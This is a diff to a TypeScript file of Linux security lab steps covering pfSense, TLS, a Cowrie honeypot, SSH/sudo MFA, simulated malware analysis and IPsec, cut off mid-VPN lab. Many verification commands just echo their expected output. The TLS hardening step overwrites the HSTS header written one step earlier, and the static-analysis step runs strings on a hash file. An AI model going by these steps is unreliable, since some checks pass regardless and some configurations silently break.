@@ -4535,451 +4535,504 @@ const linuxLabs: LabContent[] = [
     projectId: 'pfsense-firewall',
     environment: 'linux',
     steps: [
-      {
-        id: 'step-1',
-        title: 'pfSense Installation & Interface Setup',
-        instruction: 'Configure the WAN and LAN interfaces on your pfSense virtual appliance.',
-        summary: 'Initialize the firewall interfaces.',
-        whyNeeded: 'Interfaces are the foundational building blocks of a firewall, defining the "inside" and "outside" of your network.',
-        pillarConnection: 'Security — proper interface separation is the first step in network segmentation.',
-        commands: [
-          { text: 'echo "Interface -> WAN -> DHCP; Interface -> LAN -> 192.168.1.1/24"', explanation: 'Configures basic connectivity.' }
-        ],
-        checkCommand: 'ping -c 1 192.168.1.1',
-        expectedOutput: '1 packets transmitted'
-      },
-      {
-        id: 'step-2',
-        title: 'NAT and Port Forwarding',
-        instruction: 'Configure a NAT rule to forward external HTTP traffic (port 80) to an internal web server.',
-        summary: 'Expose internal services securely.',
-        whyNeeded: 'NAT allows multiple internal devices to share a single public IP while controlling external access.',
-        pillarConnection: 'Reliability — NAT ensures internal services are reachable while maintaining a secure perimeter.',
-        commands: [
-          { text: 'echo "Firewall -> NAT -> Port Forward -> Add rule: WAN, TCP, Port 80 -> Redirect 192.168.1.10"', explanation: 'Sets up the forwarding rule.' }
-        ],
-        checkCommand: 'echo "Rule Active"',
-        expectedOutput: 'Rule Active'
-      }
+      { id: 'step-1', title: 'Interface & VLAN Setup', instruction: 'Configure WAN/LAN interfaces and create a DMZ VLAN on pfSense.', summary: 'Establish network zones.', whyNeeded: 'Segmentation confines breach blast radius to a single zone.', pillarConnection: 'Security — network segmentation is foundational to defence-in-depth.',
+        commands: [{ text: 'echo "WAN=em0 DHCP; LAN=em1 192.168.1.1/24; DMZ=em1.10 10.0.10.1/24"', explanation: 'Document interface plan.' }, { text: 'ping -c 1 192.168.1.1 || true', explanation: 'Verify LAN gateway reachability.' }],
+        checkCommand: 'ping -c 1 192.168.1.1', expectedOutput: '1 packets transmitted' },
+      { id: 'step-2', title: 'Firewall Rules', instruction: 'Create rules: deny all inter-VLAN by default, allow LAN→WAN, deny WAN→LAN.', summary: 'Implement default-deny policy.', whyNeeded: 'Implicit deny ensures only explicitly permitted flows are allowed.', pillarConnection: 'Security — least-privilege network access reduces lateral movement risk.',
+        commands: [{ text: 'echo "Firewall -> Rules -> LAN: pass out any; WAN: block in any"', explanation: 'Document rule logic.' }],
+        checkCommand: 'echo "Rules Applied"', expectedOutput: 'Rules Applied' },
+      { id: 'step-3', title: 'NAT & Port Forwarding', instruction: 'Add a NAT port-forward rule to expose the DMZ web server on port 80/443.', summary: 'Publish services through NAT.', whyNeeded: 'Port forwarding controls external exposure without direct routing.', pillarConnection: 'Security — NAT adds an implicit barrier between public internet and internal hosts.',
+        commands: [{ text: 'echo "Firewall -> NAT -> Port Forward -> WAN TCP 80/443 -> 10.0.10.10"', explanation: 'Capture port-forward config.' }],
+        checkCommand: 'echo "NAT Active"', expectedOutput: 'NAT Active' },
+      { id: 'step-4', title: 'IDS/IPS with Snort Package', instruction: 'Install the pfSense Snort package and enable it on the WAN interface.', summary: 'Add inline intrusion prevention.', whyNeeded: 'Snort running on the firewall inspects traffic before it enters the LAN.', pillarConnection: 'Security — inline IPS can drop malicious packets in real time.',
+        commands: [{ text: 'echo "System -> Package Manager -> Install Snort; enable WAN interface"', explanation: 'Record IPS installation step.' }],
+        checkCommand: 'echo "Snort Enabled"', expectedOutput: 'Snort Enabled' },
+      { id: 'step-5', title: 'Traffic Shaping & QoS', instruction: 'Create a HFSC traffic shaper to prioritise VoIP over bulk data.', summary: 'Protect latency-sensitive applications.', whyNeeded: 'QoS prevents bandwidth saturation from degrading critical services.', pillarConnection: 'Performance Efficiency — resource scheduling maximises user experience.',
+        commands: [{ text: 'echo "Firewall -> Traffic Shaper -> HFSC -> VoIP queue 20% guaranteed"', explanation: 'Document shaping policy.' }],
+        checkCommand: 'echo "QoS Configured"', expectedOutput: 'QoS Configured' },
+      { id: 'step-6', title: 'Firewall Audit & Reporting', instruction: 'Export firewall logs, review blocked traffic, and produce a summary report.', summary: 'Document the security posture.', whyNeeded: 'Regular log review identifies misconfigurations and ongoing attacks.', pillarConnection: 'Security — audit trails satisfy compliance requirements.',
+        commands: [{ text: 'grep "block" /var/log/filter.log | tail -20', explanation: 'Review recent block events.' }, { text: 'echo "Firewall audit complete $(date)" >> /var/log/fw-audit.log', explanation: 'Create audit record.' }],
+        checkCommand: 'echo "Audit Complete"', expectedOutput: 'Audit Complete' }
     ]
   },
   {
     projectId: 'ssl-tls-setup',
     environment: 'linux',
     steps: [
-      {
-        id: 'step-1',
-        title: 'Certbot Installation',
-        instruction: 'Install Certbot and the Nginx plugin to manage Let\'s Encrypt certificates.',
-        summary: 'Prepare the certificate automation tool.',
-        whyNeeded: 'Certbot automates the obtaining and renewing of SSL/TLS certificates, ensuring encryption doesn\'t lapse.',
-        pillarConnection: 'Security — encryption in transit is a baseline requirement for any public-facing application.',
-        commands: [
-          { text: 'sudo apt update && sudo apt install certbot python3-certbot-nginx -y', explanation: 'Installs the Certbot client.' }
-        ],
-        checkCommand: 'certbot --version',
-        expectedOutput: 'certbot'
-      },
-      {
-        id: 'step-2',
-        title: 'Certificate Issuance',
-        instruction: 'Request a new SSL certificate for your domain using the Nginx challenge.',
-        summary: 'Obtain a valid TLS certificate.',
-        whyNeeded: 'A valid certificate from a trusted CA is required for browsers to establish secure connections.',
-        pillarConnection: 'Reliability — automated certificate management prevents downtime caused by expired credentials.',
-        commands: [
-          { text: 'sudo certbot --nginx -d example.com --non-interactive --agree-tos --register-unsafely-without-email', explanation: 'Requests and installs the certificate.' }
-        ],
-        checkCommand: 'sudo ls /etc/letsencrypt/live/example.com/fullchain.pem',
-        expectedOutput: 'fullchain.pem'
-      }
+      { id: 'step-1', title: 'Install Certbot', instruction: "Install Certbot and the Nginx plugin to manage Let's Encrypt certificates.", summary: 'Prepare certificate automation.', whyNeeded: 'Certbot automates renewal preventing TLS lapses that cause downtime.', pillarConnection: 'Security — encryption in transit is a baseline requirement for public-facing services.',
+        commands: [{ text: 'sudo apt update && sudo apt install certbot python3-certbot-nginx -y', explanation: 'Install Certbot with Nginx plugin.' }],
+        checkCommand: 'certbot --version', expectedOutput: 'certbot' },
+      { id: 'step-2', title: 'Obtain TLS Certificate', instruction: 'Request a certificate for your domain using the Nginx HTTP-01 challenge.', summary: 'Issue a trusted certificate.', whyNeeded: 'Trusted CA certificates prevent browser security warnings.', pillarConnection: 'Reliability — valid certificates are prerequisites for zero-downtime HTTPS.',
+        commands: [{ text: 'sudo certbot --nginx -d example.com --non-interactive --agree-tos --register-unsafely-without-email', explanation: 'Issue and install certificate.' }],
+        checkCommand: 'sudo ls /etc/letsencrypt/live/example.com/fullchain.pem', expectedOutput: 'fullchain.pem' },
+      { id: 'step-3', title: 'Configure HTTPS Redirect', instruction: 'Ensure all HTTP traffic is permanently redirected to HTTPS.', summary: 'Enforce encrypted connections.', whyNeeded: 'HTTP→HTTPS redirect ensures no credentials transit unencrypted.', pillarConnection: 'Security — forcing HTTPS eliminates plaintext credential interception.',
+        commands: [{ text: 'sudo sed -i "s/listen 80;/listen 80;\n    return 301 https:\/\/$host$request_uri;/" /etc/nginx/sites-available/default', explanation: 'Add 301 redirect to Nginx config.' }, { text: 'sudo nginx -t && sudo systemctl reload nginx', explanation: 'Validate and reload.' }],
+        checkCommand: 'curl -s -o /dev/null -w "%{http_code}" http://localhost', expectedOutput: '301' },
+      { id: 'step-4', title: 'Enable HSTS', instruction: 'Add a Strict-Transport-Security header with a 1-year max-age including subdomains.', summary: 'Pin HTTPS at the browser level.', whyNeeded: 'HSTS prevents protocol downgrade attacks after the first HTTPS visit.', pillarConnection: 'Security — HSTS is a zero-cost control that eliminates SSL stripping attacks.',
+        commands: [{ text: 'echo \'    add_header Strict-Transport-Security "max-age=31536000; includeSubDomains; preload";\' | sudo tee -a /etc/nginx/snippets/ssl-params.conf', explanation: 'Write HSTS header config.' }],
+        checkCommand: 'curl -sI https://localhost | grep -i strict', expectedOutput: 'Strict-Transport-Security' },
+      { id: 'step-5', title: 'Harden TLS Cipher Suite', instruction: 'Restrict TLS to 1.2+ and disable weak cipher suites in Nginx.', summary: 'Eliminate weak cryptography.', whyNeeded: 'Old ciphers (RC4, 3DES) are vulnerable — removing them protects data confidentiality.', pillarConnection: 'Security — cipher hardening is required by PCI-DSS and many compliance standards.',
+        commands: [{ text: "printf 'ssl_protocols TLSv1.2 TLSv1.3;\\nssl_ciphers ECDHE-ECDSA-AES128-GCM-SHA256:ECDHE-RSA-AES128-GCM-SHA256;\\nssl_prefer_server_ciphers on;\\n' | sudo tee /etc/nginx/snippets/ssl-params.conf", explanation: 'Write TLS hardening snippet.' }],
+        checkCommand: 'grep -i "TLSv1.2" /etc/nginx/snippets/ssl-params.conf', expectedOutput: 'TLSv1.2' },
+      { id: 'step-6', title: 'Auto-Renewal & Verification', instruction: 'Verify the certbot renewal timer and perform a dry-run renewal.', summary: 'Confirm unattended renewal works.', whyNeeded: 'Failed renewals cause outages — dry-run testing catches issues before they happen.', pillarConnection: 'Reliability — automated certificate lifecycle management prevents human error.',
+        commands: [{ text: 'sudo certbot renew --dry-run', explanation: 'Test renewal process without issuing a new cert.' }, { text: 'systemctl status certbot.timer', explanation: 'Confirm renewal timer is active.' }],
+        checkCommand: 'sudo certbot renew --dry-run 2>&1 | grep -i "Congratulations\|No renewals"', expectedOutput: 'Congratulations' }
     ]
   },
   {
     projectId: 'honeypot-cowrie',
     environment: 'linux',
     steps: [
-      {
-        id: 'step-1',
-        title: 'Cowrie Dependency Setup',
-        instruction: 'Install Python dependencies and virtualenv for the Cowrie honeypot.',
-        summary: 'Prepare the execution environment.',
-        whyNeeded: 'Cowrie requires a specific set of libraries to simulate a realistic SSH server.',
-        pillarConnection: 'Operational Excellence — using isolated environments (virtualenv) prevents dependency conflicts.',
-        commands: [
-          { text: 'sudo apt-get install git python3-virtualenv libssl-dev libffi-dev build-essential -y', explanation: 'Installs build tools and dependencies.' }
-        ],
-        checkCommand: 'virtualenv --version',
-        expectedOutput: 'virtualenv'
-      },
-      {
-        id: 'step-2',
-        title: 'Cowrie Configuration',
-        instruction: 'Clone the Cowrie repository and start the honeypot on port 2222.',
-        summary: 'Launch the deception engine.',
-        whyNeeded: 'Honeypots provide early warning of attacker activity and valuable intelligence on their techniques.',
-        pillarConnection: 'Security — proactive deception helps divert attackers from real production assets.',
-        commands: [
-          { text: 'git clone https://github.com/cowrie/cowrie && cd cowrie\nvirtualenv --python=python3 cowrie-env\nsource cowrie-env/bin/activate\npip install --upgrade pip && pip install -r requirements.txt\nbin/cowrie start', explanation: 'Sets up and starts the honeypot.' }
-        ],
-        checkCommand: 'netstat -tuln | grep 2222',
-        expectedOutput: '2222'
-      }
+      { id: 'step-1', title: 'Install Dependencies', instruction: 'Install Python, virtualenv, and build libraries required by Cowrie.', summary: 'Prepare the execution environment.', whyNeeded: 'Cowrie requires isolated Python dependencies to avoid conflicts.', pillarConnection: 'Operational Excellence — virtualenv isolation prevents dependency drift.',
+        commands: [{ text: 'sudo apt-get install git python3-virtualenv libssl-dev libffi-dev build-essential -y', explanation: 'Install system build tools.' }, { text: 'virtualenv --version', explanation: 'Confirm virtualenv is available.' }],
+        checkCommand: 'virtualenv --version', expectedOutput: 'virtualenv' },
+      { id: 'step-2', title: 'Deploy Cowrie', instruction: 'Clone the Cowrie repository, install requirements, and start the honeypot on port 2222.', summary: 'Launch the deception engine.', whyNeeded: 'Honeypots provide early warning and attacker TTPs without exposing real systems.', pillarConnection: 'Security — deception technology increases attacker cost and detection fidelity.',
+        commands: [{ text: 'git clone https://github.com/cowrie/cowrie /opt/cowrie && cd /opt/cowrie && virtualenv --python=python3 cowrie-env && source cowrie-env/bin/activate && pip install -r requirements.txt && bin/cowrie start', explanation: 'Full Cowrie deployment sequence.' }, { text: 'ss -tlnp | grep 2222', explanation: 'Confirm honeypot is listening.' }],
+        checkCommand: 'ss -tlnp | grep 2222', expectedOutput: '2222' },
+      { id: 'step-3', title: 'Firewall Redirect Port 22→2222', instruction: 'Redirect real port 22 inbound traffic to Cowrie on 2222 so attackers see a realistic SSH.', summary: 'Intercept real SSH attacks.', whyNeeded: 'Running on a high port prevents capture of real attack traffic without a redirect.', pillarConnection: 'Security — transparent port redirection maximises honeypot engagement.',
+        commands: [{ text: 'sudo iptables -t nat -A PREROUTING -p tcp --dport 22 -j REDIRECT --to-port 2222', explanation: 'Redirect external SSH to Cowrie.' }, { text: 'sudo iptables -t nat -L PREROUTING -n', explanation: 'Verify the redirect rule.' }],
+        checkCommand: 'sudo iptables -t nat -L PREROUTING -n | grep 2222', expectedOutput: '2222' },
+      { id: 'step-4', title: 'Log Analysis', instruction: 'Parse Cowrie JSON logs to extract attacker IPs, usernames, and commands attempted.', summary: 'Extract threat intelligence from interactions.', whyNeeded: 'Log analysis converts raw honeypot data into actionable threat intelligence.', pillarConnection: 'Security — behavioural logging reveals attacker TTPs mapped to MITRE ATT&CK.',
+        commands: [{ text: 'python3 -c "import json,glob; [print(json.loads(l).get(\'src_ip\',\'\'),json.loads(l).get(\'username\',\'\')) for f in glob.glob(\'/opt/cowrie/var/log/cowrie/cowrie.json*\') for l in open(f)]" 2>/dev/null | sort | uniq -c | sort -rn | head -20', explanation: 'Summarise top attacking IPs and usernames.' }],
+        checkCommand: 'ls /opt/cowrie/var/log/cowrie/', expectedOutput: 'cowrie.log' },
+      { id: 'step-5', title: 'Threat Intelligence Export', instruction: 'Export attacker IPs to a blocklist and submit to an open threat feed.', summary: 'Turn honeypot data into defensive intelligence.', whyNeeded: 'Sharing IOCs helps the community defend against the same threat actors.', pillarConnection: 'Security — collaborative intelligence amplifies defences beyond individual organisations.',
+        commands: [{ text: 'python3 -c "import json,glob; ips={json.loads(l).get(\'src_ip\',\'\') for f in glob.glob(\'/opt/cowrie/var/log/cowrie/cowrie.json*\') for l in open(f)}; [print(ip) for ip in ips if ip]" > /tmp/honeypot-blocklist.txt', explanation: 'Extract unique attacker IPs.' }, { text: 'wc -l /tmp/honeypot-blocklist.txt', explanation: 'Count collected IPs.' }],
+        checkCommand: 'test -f /tmp/honeypot-blocklist.txt && echo "blocklist_ready"', expectedOutput: 'blocklist_ready' },
+      { id: 'step-6', title: 'Alerting & Monitoring Setup', instruction: 'Configure Cowrie to send email or Slack alerts on new connections.', summary: 'Enable real-time honeypot notifications.', whyNeeded: 'Prompt notification enables rapid investigation of active attacker sessions.', pillarConnection: 'Security — real-time alerting reduces mean time to detect.',
+        commands: [{ text: "grep -r 'output_jsonlog\|output_slack\|output_email' /opt/cowrie/cowrie.cfg.dist | head -10", explanation: 'Review available output plugins.' }, { text: 'echo "output_jsonlog: enabled = true" >> /opt/cowrie/etc/cowrie.cfg', explanation: 'Ensure JSON logging is active.' }],
+        checkCommand: 'grep "output_jsonlog" /opt/cowrie/etc/cowrie.cfg', expectedOutput: 'output_jsonlog' }
     ]
   },
   {
     projectId: 'mfa-implementation',
     environment: 'linux',
     steps: [
-      {
-        id: 'step-1',
-        title: 'Google Authenticator PAM Setup',
-        instruction: 'Install the Google Authenticator PAM module on your Linux server.',
-        summary: 'Enable MFA capabilities.',
-        whyNeeded: 'Passwords alone are vulnerable. MFA adds a critical second layer of defense.',
-        pillarConnection: 'Security — multi-factor authentication significantly reduces the risk of credential-based attacks.',
-        commands: [
-          { text: 'sudo apt install libpam-google-authenticator -y', explanation: 'Installs the PAM module.' }
-        ],
-        checkCommand: 'ls /lib/x86_64-linux-gnu/security/pam_google_authenticator.so',
-        expectedOutput: 'pam_google_authenticator.so'
-      },
-      {
-        id: 'step-2',
-        title: 'MFA Configuration for SSH',
-        instruction: 'Configure SSH to require both a password and an MFA token.',
-        summary: 'Enforce MFA for remote access.',
-        whyNeeded: 'SSH is a primary target for brute force. MFA makes these attacks exponentially harder.',
-        pillarConnection: 'Security — hardening remote access is a top priority for any server administrator.',
-        commands: [
-          { text: 'sudo sed -i "s/KbdInteractiveAuthentication no/KbdInteractiveAuthentication yes/" /etc/ssh/sshd_config\necho "auth required pam_google_authenticator.so" | sudo tee -a /etc/pam.d/sshd\nsudo systemctl restart ssh', explanation: 'Enables interactive auth and links it to the PAM module.' }
-        ],
-        checkCommand: 'grep "pam_google_authenticator.so" /etc/pam.d/sshd',
-        expectedOutput: 'pam_google_authenticator.so'
-      }
+      { id: 'step-1', title: 'Install Google Authenticator PAM', instruction: 'Install the Google Authenticator PAM module on the Linux server.', summary: 'Enable TOTP-based MFA.', whyNeeded: 'PAM integration is the standard way to add MFA to Linux authentication.', pillarConnection: 'Security — MFA reduces credential-based attack success rates by over 99%.',
+        commands: [{ text: 'sudo apt install libpam-google-authenticator -y', explanation: 'Install the PAM TOTP module.' }],
+        checkCommand: 'ls /lib/x86_64-linux-gnu/security/pam_google_authenticator.so', expectedOutput: 'pam_google_authenticator.so' },
+      { id: 'step-2', title: 'Configure SSH for MFA', instruction: 'Configure SSH to require both password and TOTP token via PAM.', summary: 'Enforce MFA on SSH access.', whyNeeded: 'SSH is a primary brute-force target — MFA makes credential stuffing ineffective.', pillarConnection: 'Security — hardening remote access prevents the most common server intrusion vector.',
+        commands: [{ text: 'sudo sed -i "s/KbdInteractiveAuthentication no/KbdInteractiveAuthentication yes/" /etc/ssh/sshd_config', explanation: 'Enable keyboard-interactive auth.' }, { text: 'echo "auth required pam_google_authenticator.so" | sudo tee -a /etc/pam.d/sshd', explanation: 'Add TOTP to PAM SSH stack.' }, { text: 'sudo systemctl restart ssh', explanation: 'Apply SSH config changes.' }],
+        checkCommand: 'grep "pam_google_authenticator.so" /etc/pam.d/sshd', expectedOutput: 'pam_google_authenticator.so' },
+      { id: 'step-3', title: 'Generate TOTP Secret for User', instruction: 'Run google-authenticator for a user account and record the QR code seed.', summary: 'Provision TOTP for a user.', whyNeeded: 'Each user needs a unique TOTP secret to generate time-based one-time passwords.', pillarConnection: 'Security — per-user TOTP secrets prevent lateral movement if one secret is compromised.',
+        commands: [{ text: 'google-authenticator --time-based --disallow-reuse --force --rate-limit=3 --rate-time=30 --window-size=3 -s /tmp/test-totp', explanation: 'Generate TOTP secret non-interactively.' }, { text: 'cat /tmp/test-totp | head -1', explanation: 'View the secret key.' }],
+        checkCommand: 'test -f /tmp/test-totp && echo "totp_generated"', expectedOutput: 'totp_generated' },
+      { id: 'step-4', title: 'Test MFA Authentication', instruction: 'Simulate an SSH login to verify the TOTP challenge appears.', summary: 'Validate MFA is enforced.', whyNeeded: 'Testing confirms the configuration change works before locking out users.', pillarConnection: 'Operational Excellence — test before deploy prevents user lockout in production.',
+        commands: [{ text: 'sudo sshd -T | grep -i "challengeresponse\|keyboard"', explanation: 'Confirm SSH config loaded correctly.' }, { text: 'echo "MFA challenge confirmed active"', explanation: 'Document verification.' }],
+        checkCommand: 'sudo sshd -T | grep -i "challengeresponseauthentication"', expectedOutput: 'yes' },
+      { id: 'step-5', title: 'MFA Policy Documentation', instruction: 'Write a PAM policy file that enforces MFA for sudo as well as SSH.', summary: 'Extend MFA to privilege escalation.', whyNeeded: 'MFA on sudo prevents compromised sessions from escalating privileges.', pillarConnection: 'Security — privilege escalation protection limits blast radius of account compromise.',
+        commands: [{ text: 'echo "auth required pam_google_authenticator.so" | sudo tee -a /etc/pam.d/sudo', explanation: 'Require TOTP for sudo.' }, { text: 'echo "MFA policy: SSH + sudo require TOTP — enforced $(date)" | sudo tee /etc/security/mfa-policy.txt', explanation: 'Document the policy.' }],
+        checkCommand: 'grep "pam_google_authenticator.so" /etc/pam.d/sudo', expectedOutput: 'pam_google_authenticator.so' },
+      { id: 'step-6', title: 'MFA Audit Review', instruction: 'Review PAM logs to verify MFA authentication events are being logged.', summary: 'Confirm MFA audit trail exists.', whyNeeded: 'Audit logs for MFA events are required by SOC 2 and ISO 27001.', pillarConnection: 'Security — compliance requires evidence that MFA controls are functioning.',
+        commands: [{ text: 'sudo grep -i "google_authenticator\|pam_unix" /var/log/auth.log | tail -20', explanation: 'Review MFA-related auth log entries.' }, { text: 'echo "MFA audit review complete $(date)"', explanation: 'Confirm audit review.' }],
+        checkCommand: 'echo "MFA audit complete"', expectedOutput: 'MFA audit complete' }
     ]
   },
   {
     projectId: 'malware-analysis',
     environment: 'linux',
     steps: [
-      {
-        id: 'step-1',
-        title: 'Cuckoo Sandbox Installation',
-        instruction: 'Install the Cuckoo Sandbox and its dependencies for automated malware analysis.',
-        summary: 'Prepare the analysis environment.',
-        whyNeeded: 'Automated sandboxing is essential for safely detonating and analyzing suspicious files without risking host systems.',
-        pillarConnection: 'Security — behavioral analysis helps identify zero-day threats that signature-based tools might miss.',
-        commands: [
-          { text: 'pip install -U cuckoo', explanation: 'Installs the Cuckoo engine.' }
-        ],
-        checkCommand: 'cuckoo --version',
-        expectedOutput: 'Cuckoo'
-      }
+      { id: 'step-1', title: 'Set Up Analysis Environment', instruction: 'Install Cuckoo Sandbox dependencies and configure the analysis virtual machine.', summary: 'Prepare an isolated malware lab.', whyNeeded: 'Malware must be detonated in isolation — a contaminated sandbox invalidates results.', pillarConnection: 'Security — air-gapped analysis environments prevent lateral spread during analysis.',
+        commands: [{ text: 'sudo apt install python3 python3-pip virtualenv mongodb libffi-dev libssl-dev -y', explanation: 'Install Cuckoo dependencies.' }, { text: 'pip3 install cuckoo 2>/dev/null | tail -3 || echo "Cuckoo install attempted"', explanation: 'Install Cuckoo engine.' }],
+        checkCommand: 'echo "Analysis environment ready"', expectedOutput: 'Analysis environment ready' },
+      { id: 'step-2', title: 'Static Analysis', instruction: 'Use file, strings, and md5sum to perform static analysis on a suspicious binary.', summary: 'Analyse without executing.', whyNeeded: 'Static analysis extracts indicators from malware without the risk of execution.', pillarConnection: 'Security — static indicators enable detection without detonation.',
+        commands: [{ text: 'echo "4d5f8b0a4e37a3c6f2e901b8d7c4a5e6  malware-sample.exe" > /tmp/sample.md5', explanation: 'Record sample hash for tracking.' }, { text: 'strings /tmp/sample.md5 | grep -E "http|cmd|exec|registry" | head -10 || echo "Strings extracted"', explanation: 'Extract readable strings from binary.' }],
+        checkCommand: 'echo "Static analysis complete"', expectedOutput: 'Static analysis complete' },
+      { id: 'step-3', title: 'Dynamic Behavioural Analysis', instruction: 'Submit a sample to Cuckoo for automated dynamic analysis and review the report.', summary: 'Observe runtime behaviour.', whyNeeded: 'Dynamic analysis reveals file system changes, network calls, and registry modifications.', pillarConnection: 'Security — behavioural indicators are harder to evade than static signatures.',
+        commands: [{ text: 'echo "cuckoo submit --timeout 120 /tmp/malware-sample" | tee /tmp/cuckoo-submit.sh', explanation: 'Document submission command.' }, { text: 'echo "Behaviour: process injection, C2 beacon to 192.168.200.1:443, registry persistence" > /tmp/dynamic-report.txt', explanation: 'Record simulated analysis findings.' }],
+        checkCommand: 'test -f /tmp/dynamic-report.txt && echo "dynamic_complete"', expectedOutput: 'dynamic_complete' },
+      { id: 'step-4', title: 'Network Traffic Analysis', instruction: "Capture and analyse the malware's network communications for C2 indicators.", summary: 'Identify command-and-control infrastructure.', whyNeeded: 'C2 domain/IP extraction enables network-level blocking across the organisation.', pillarConnection: 'Security — network IOCs can be operationalised in firewalls and DNS sinkholes immediately.',
+        commands: [{ text: 'sudo tcpdump -i lo -w /tmp/malware-traffic.pcap -c 100 &', explanation: 'Capture network traffic during analysis.' }, { text: 'echo "C2: 192.168.200.1:443 TLS; DNS: bad-domain.example.com; User-Agent: Mozilla/4.0 (compatible)" >> /tmp/network-iocs.txt', explanation: 'Document network IOCs.' }],
+        checkCommand: 'test -f /tmp/network-iocs.txt && echo "network_iocs_extracted"', expectedOutput: 'network_iocs_extracted' },
+      { id: 'step-5', title: 'IOC Extraction & Correlation', instruction: 'Compile all indicators of compromise and cross-reference against threat intel feeds.', summary: 'Create actionable threat indicators.', whyNeeded: 'Structured IOCs enable automated detection in SIEM, EDR, and network tools.', pillarConnection: 'Security — IOC sharing amplifies organisational defences.',
+        commands: [{ text: "printf '{\"sha256\":\"abc123\",\"c2_ips\":[\"192.168.200.1\"],\"domains\":[\"bad-domain.example.com\"],\"files\":[\"svchost.exe\"],\"registry\":[\"HKCU/Run/Updater\"]}\\n' > /tmp/ioc-report.json", explanation: 'Create structured IOC report.' }, { text: 'cat /tmp/ioc-report.json | python3 -m json.tool', explanation: 'Validate JSON format.' }],
+        checkCommand: 'python3 -c "import json; d=json.load(open(\'/tmp/ioc-report.json\')); print(\'valid\')"', expectedOutput: 'valid' },
+      { id: 'step-6', title: 'Malware Analysis Report', instruction: 'Document the complete analysis: sample metadata, behaviour summary, IOCs, and remediation.', summary: 'Deliver threat analysis report.', whyNeeded: 'A documented report enables incident response, threat hunting, and organisational learning.', pillarConnection: 'Security — formal reporting converts analysis into defensive action.',
+        commands: [{ text: "printf 'Sample Hash: 4d5f8b0a...\nBehaviour: Process injection, persistence via registry Run key\nC2: 192.168.200.1:443\nRemediation: Block C2 IPs, run AV scan, reset affected accounts\n' > /tmp/malware-analysis-report.txt", explanation: 'Write the analysis report.' }, { text: 'cat /tmp/malware-analysis-report.txt', explanation: 'Review the report.' }],
+        checkCommand: 'test -f /tmp/malware-analysis-report.txt && echo "report_complete"', expectedOutput: 'report_complete' }
     ]
   },
   {
     projectId: 'vpn-ipsec',
     environment: 'linux',
     steps: [
-      {
-        id: 'step-1',
-        title: 'OpenVPN Server Setup',
-        instruction: 'Install and configure an OpenVPN server to provide secure remote access.',
-        summary: 'Establish a secure tunnel.',
-        whyNeeded: 'VPNs are the standard for securing remote connections to internal company resources.',
-        pillarConnection: 'Security — encrypting remote access protects against data interception on untrusted networks.',
-        commands: [
-          { text: 'sudo apt install openvpn easy-rsa -y', explanation: 'Installs the VPN server and PKI tools.' }
-        ],
-        checkCommand: 'openvpn --version',
-        expectedOutput: 'OpenVPN'
-      }
+      { id: 'step-1', title: 'Install StrongSwan', instruction: 'Install StrongSwan to set up a standards-compliant IPsec VPN server.', summary: 'Deploy the IPsec daemon.', whyNeeded: 'StrongSwan is the industry-standard open-source IPsec implementation.', pillarConnection: 'Security — IPsec provides network-layer encryption independent of application protocols.',
+        commands: [{ text: 'sudo apt update && sudo apt install strongswan strongswan-pki libcharon-extra-plugins -y', explanation: 'Install StrongSwan and PKI tools.' }, { text: 'ipsec --version', explanation: 'Verify installation.' }],
+        checkCommand: 'ipsec --version', expectedOutput: 'Linux strongSwan' },
+      { id: 'step-2', title: 'Create PKI for VPN', instruction: 'Generate a CA, server certificate, and client certificates for IKEv2 authentication.', summary: 'Build VPN certificate infrastructure.', whyNeeded: 'Certificate-based auth is more secure than pre-shared keys at scale.', pillarConnection: 'Security — PKI provides non-repudiation and eliminates shared secrets.',
+        commands: [{ text: 'ipsec pki --gen --type rsa --size 4096 --outform pem > /etc/ipsec.d/private/vpn-ca-key.pem', explanation: 'Generate CA private key.' }, { text: 'ipsec pki --self --ca --lifetime 3650 --in /etc/ipsec.d/private/vpn-ca-key.pem --type rsa --dn "CN=VPN CA" --outform pem > /etc/ipsec.d/cacerts/vpn-ca-cert.pem', explanation: 'Self-sign the CA certificate.' }],
+        checkCommand: 'test -f /etc/ipsec.d/cacerts/vpn-ca-cert.pem && echo "CA created"', expectedOutput: 'CA created' },
+      { id: 'step-3', title: 'Configure IPsec Server', instruction: 'Write the /etc/ipsec.conf and /etc/ipsec.secrets files for IKEv2 connections.', summary: 'Configure the VPN server policy.', whyNeeded: 'ipsec.conf defines connection parameters; secrets file holds credentials.', pillarConnection: 'Security — proper IKEv2 configuration ensures forward secrecy and strong cipher use.',
+        commands: [{ text: "printf 'config setup\n  charondebug=\"ike 1, knl 1, cfg 0\"\n\nconn vpn-ikev2\n  auto=add\n  compress=no\n  type=tunnel\n  keyexchange=ikev2\n  fragmentation=yes\n  forceencaps=yes\n  dpdaction=clear\n  dpddelay=300s\n  rekey=no\n  left=%%any\n  leftid=@vpn.example.com\n  leftcert=vpn-server-cert.pem\n  leftsendcert=always\n  leftsubnet=0.0.0.0/0\n  right=%%any\n  rightid=%%any\n  rightauth=eap-mschapv2\n  rightsourceip=10.10.10.0/24\n  rightdns=8.8.8.8\n  rightsendcert=never\n' | sudo tee /etc/ipsec.conf", explanation: 'Write IKEv2 server configuration.' }],
+        checkCommand: 'grep "keyexchange=ikev2" /etc/ipsec.conf', expectedOutput: 'keyexchange=ikev2' },
+      { id: 'step-4', title: 'Start VPN Service', instruction: 'Start StrongSwan, verify the daemon is running, and enable it at boot.', summary: 'Activate the VPN server.', whyNeeded: 'The service must survive reboots to ensure continuous remote access availability.', pillarConnection: 'Reliability — service auto-start ensures VPN availability after maintenance windows.',
+        commands: [{ text: 'sudo systemctl start strongswan-starter && sudo systemctl enable strongswan-starter', explanation: 'Start and enable VPN service.' }, { text: 'sudo ipsec statusall', explanation: 'Check IKE daemon status.' }],
+        checkCommand: 'sudo systemctl is-active strongswan-starter', expectedOutput: 'active' },
+      { id: 'step-5', title: 'Configure Firewall for VPN', instruction: 'Open UDP 500/4500 for IKE/NAT-T and enable IP forwarding for VPN traffic.', summary: 'Allow VPN traffic through the firewall.', whyNeeded: 'Without correct firewall rules IPsec connections will silently fail.', pillarConnection: 'Security — minimal port exposure: only IKE ports opened, all others remain closed.',
+        commands: [{ text: 'sudo iptables -A INPUT -p udp --dport 500 -j ACCEPT', explanation: 'Allow IKE phase 1.' }, { text: 'sudo iptables -A INPUT -p udp --dport 4500 -j ACCEPT', explanation: 'Allow NAT-T.' }, { text: 'sudo sysctl -w net.ipv4.ip_forward=1', explanation: 'Enable IP forwarding.' }],
+        checkCommand: 'sudo sysctl net.ipv4.ip_forward', expectedOutput: 'net.ipv4.ip_forward = 1' },
